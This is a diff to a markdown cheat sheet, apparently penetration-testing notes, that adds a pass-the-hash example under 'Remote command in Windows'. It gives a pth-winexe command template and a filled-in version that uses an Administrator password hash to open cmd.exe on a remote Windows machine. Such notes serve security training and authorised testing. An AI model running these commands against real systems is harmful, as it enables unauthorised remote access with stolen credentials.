@@ -42,6 +42,8 @@ pth in Kali
 * pth-wmis: executes a command using WMI on remote computers
 
 ### 3.1 Remote command in Windows
+* `pth-winexe -U WORKGROUP/Administrator%hash:hash //victim-ip cmd.exe`
+* Example: `pth-winexe -U WORKGROUP/Administrator%aad3b435b51404eeaad3b435b51404ee:C0F2E311D3F450A7FF2571BB59FBEDE5 //192.168.1.25 cmd.exe`
 
 
 
